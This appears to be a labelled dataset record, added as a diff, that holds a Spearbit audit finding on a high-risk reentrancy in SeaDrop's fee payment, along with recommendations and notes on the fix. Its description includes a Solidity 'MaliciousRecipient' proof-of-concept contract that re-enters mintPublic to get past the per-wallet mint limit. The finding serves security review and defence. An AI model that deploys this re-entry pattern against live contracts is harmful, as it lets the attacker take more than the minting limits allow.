@@ -1,0 +1,109 @@
+{
+  "assignment": {
+    "category": "reentrancy",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "reentrancy.cross_contract_reentrancy"
+    ],
+    "subcategory": "cross_contract_reentrancy"
+  },
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## Vulnerability Report\n\n## Severity\n**High Risk**\n\n## Context\n`SeaDrop.sol#L586`\n\n## Description\nIn case of a `mintPublic` call, the function `_checkMintQuantity` checks whether the minter has exceeded the parameter `maxMintsPerWallet`, among other things. However, re-entrancy in the above fee dispersal mechanism can be used to circumvent the check.\n\nThe following is an example contract that can be employed by the `feeRecipient` (assume that `maxMintsPerWallet` is 1):\n\n```solidity\ncontract MaliciousRecipient {\n    bool public startAttack;\n    address public token;\n    SeaDrop public seaDrop;\n\n    fallback() external payable {\n        if (startAttack) {\n            startAttack = false;\n            seaDrop.mintPublic{value: 1 ether}({\n                nftContract: token,\n                feeRecipient: address(this),\n                minterIfNotPayer: address(this),\n                quantity: 1\n            });\n        }\n    }\n\n    // Call `attack` with at least 2 ether.\n    function attack(SeaDrop _seaDrop, address _token) external payable {\n        token = _token;\n        seaDrop = _seaDrop;\n        startAttack = true;\n        _seaDrop.mintPublic{value: 1 ether}({\n            nftContract: _token,\n            feeRecipient: address(this),\n            minterIfNotPayer: address(this),\n            quantity: 1\n        });\n        token = address(0);\n        seaDrop = SeaDrop(address(0));\n    }\n}\n```\n\nThis is especially problematic when the parameter `PublicDrop.restrictFeeRecipients` is set to `false`, in which case, anyone can circumvent the max mints check, making it a high severity issue. In the other case, only privileged users (i.e., those who should be part of `_allowedFeeRecipients[nftContract]` mapping) would be able to circumvent the check\u2014lower severity due to the needed privileged access.\n\nAdditionally, `creatorPaymentAddress` can use re-entrancy to bypass the same check. See `SeaDrop.sol#L571`.\n\n## Recommendation\nThere are two ways to fix the above issue:\n1. Code paths that disperse the ETH as fees should have reentrancy locks set.\n2. Change `safeTransferETH` to use `.transfer` that only forwards the \"call stipend\" amount of gas to the sub-call. This may break some smart contract wallets from receiving the ETH.\n\n**OpenSea**: Added reentrancy lock (+ test), and (before this commit) mint was rearranged to be before payment. See commit `160c034`.\n\n**Spearbit**: Acknowledged.",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Seadrop-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 3,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 4,
+    "github_link": "",
+    "id": "6837",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Sawmon and Natalie"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Dravee"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Harikrishnan Mulackal"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Reentrancy"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Bypass limit"
+        }
+      }
+    ],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/Seadrop-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 8,
+    "protocol_id": "113",
+    "protocol_name": "SeaDrop",
+    "protocols_protocol": {
+      "name": "SeaDrop",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Leveraged Farming"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "reentrancy-of-fee-payment-can-be-used-to-circumvent-max-mints-per-wallet-check-spearbit-seadrop-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Seadrop-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report is about a high-risk issue in the SeaDrop.sol#L586 code. It is possible for a fee recipient to use re-entrancy in the fee dispersal mechanism to circumvent the check that ensures the minter has not exceeded the parameter maxMintsPerWallet. The severity of the issue depends on the value of the parameter PublicDrop.restrictFeeRecipients. If it is set to false, anyone can circumvent the max mints check, making it a high severity issue. If it is set to true, only privileged users can circumvent the check, making it a lower severity issue. The same issue can be exploited by the creatorPaymentAddress as well.\n\nTo fix the issue, two solutions are suggested. The first is to set re-entrancy locks in code paths that disperse ETH as fees. The second is to use .transfer instead of safeTransferETH to forward only the \"call stipend\" amount of gas to the sub-call. This may break some smart contracts wallets from receiving the ETH. OpenSea has already added a re-entrancy lock and Spearbit has acknowledged the issue.",
+    "title": "Reentrancy of fee payment can be used to circumvent max mints per wallet check"
+  }
+}
